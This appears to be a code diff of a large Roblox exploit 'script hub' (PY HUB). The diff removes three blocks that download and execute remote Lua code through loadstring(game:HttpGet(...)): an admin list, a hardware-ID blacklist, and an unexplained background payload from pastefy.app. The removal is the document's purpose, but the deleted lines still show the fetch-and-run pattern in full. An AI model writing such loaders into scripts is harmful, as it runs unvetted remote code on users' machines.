@@ -16888,16 +16888,6 @@ run(function()
     end)
 
     local Admin = {}
-    pcall(function()
-        local src = game:HttpGet("https://raw.githubusercontent.com/xiaopi77/xiaopi77/refs/heads/main/Roblox-Pi-Script-administrator.lua")
-        if type(src) == "string" and #src > 20 then
-            local fn = loadstring(src)
-            if fn then
-                local ok, t = pcall(fn)
-                if ok and type(t) == "table" then Admin = t end
-            end
-        end
-    end)
 
     local function isAdmin(player)
         for _, v in pairs(Admin) do
@@ -17112,9 +17102,7 @@ end
 
 local DEFAULT_REASON = "你已被列入黑名单，如需解除请加PY HUB官方群申诉，群号已复制"
 
-local success, blacklist = pcall(function()
-    return loadstring(game:HttpGet("https://raw.githubusercontent.com/xiaopi77/xiaopi77/refs/heads/main/Roblox-Pi-Script-blacklist.lua"))()
-end)
+local success, blacklist = false, nil
 
 local currentHWID = getHWID()
 local kickReason = nil
@@ -29409,12 +29397,6 @@ task.spawn(function()
 			end)
 		end
 	end
-end)
-
-task.spawn(function()
-    pcall(function()
-        loadstring(game:HttpGet("https://pastefy.app/Bgi3Vda3/raw"))()
-    end)
 end)
 
 _G.PYHUB_BUILD = "2026-11-22-shengaoli-v13-ac"
